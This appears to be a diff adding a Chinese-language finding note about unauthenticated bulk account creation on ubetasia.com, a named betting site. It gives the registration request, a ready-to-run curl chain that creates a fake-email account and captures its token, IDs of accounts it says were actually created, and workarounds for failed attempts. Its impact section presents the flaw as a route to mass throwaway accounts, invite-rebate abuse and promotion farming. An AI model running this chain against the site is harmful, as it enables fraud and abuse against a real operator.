@@ -1,0 +1,36 @@
+## 前置条件
+- 目标为 ubetasia.com（体育/博彩类站，API 前缀 /backend/*）；无需任何账号、验证码或邀请码。
+- 邮箱可随意编造（无需真实可收件——注册无邮箱核验环节），加时间戳后缀即可保证唯一。
+
+## 请求
+POST /backend/auth/register HTTP/1.1
+Host: ubetasia.com
+Content-Type: application/json
+
+{"email":"qa_probe_<epoch>@example.com","password":"<任意合规密码>","displayName":"qa_probe","acceptedTerms":true}
+
+## 判据（成立的表现）
+- HTTP 201，响应体直接含 accessToken（HS256 JWT，exp=43200s 即 12h）与 user 对象（含 id）；响应无 captcha 字段、无任何邮箱验证邮件；
+- 用该 token 调 GET /backend/auth/me（Authorization: Bearer <accessToken>）→ HTTP 200，返回 memberNo、inviteCode、agentLevel=1、permissions=[] —— 开出的是功能完整的真实 PLAYER 账号；
+- 可无限重复：换邮箱再发一次即得第二个账号（实测连开 2 个，SUB 分别 cmw1ve61p010epe0y4xvx4omf / cmw1vnduv0127pe0ys7g1kr8r，均一次成功）。
+
+## 防护不对称对照（为何判成立）
+- 登录面：3 次失败后强制 Cloudflare Turnstile（伪 token 返回 401）；
+- OTP 发送面：60s 限速；
+- 注册面：既无限速也无任何人机校验 → 三面对照下注册面是唯一缺口。
+
+## curl 一条龙
+TOK=$(curl -sS -X POST 'https://ubetasia.com/backend/auth/register' \
+  -H 'Content-Type: application/json' \
+  -d '{"email":"qa_probe_'"$(date +%s)"'@example.com","password":"<合规密码>","displayName":"qa_probe","acceptedTerms":true}' \
+  | python3 -c 'import sys,json;print(json.load(sys.stdin)["accessToken"])')
+curl -sS -H "Authorization: Bearer $TOK" 'https://ubetasia.com/backend/auth/me'   # 200 + memberNo/inviteCode 即闭环
+
+## 失败时的常见原因
+- 400 密码不合规：需满足站内强度策略（长度/字符类），换符合策略的密码即可；
+- 409 邮箱已注册：换新邮箱（时间戳后缀保证唯一）；
+- 出现 403/Turnstile 挑战：说明站点已给注册面补人机校验，本条失效，勿再耗包。
+
+## 影响
+- 无限批量开出真实玩家账号 → 批量小号 / 邀请返佣（账号自带 inviteCode）/ 促销薅羊毛的直接载体；
+- 实测时钱包为 mock/沙箱，一旦切主网该面可直接变现。
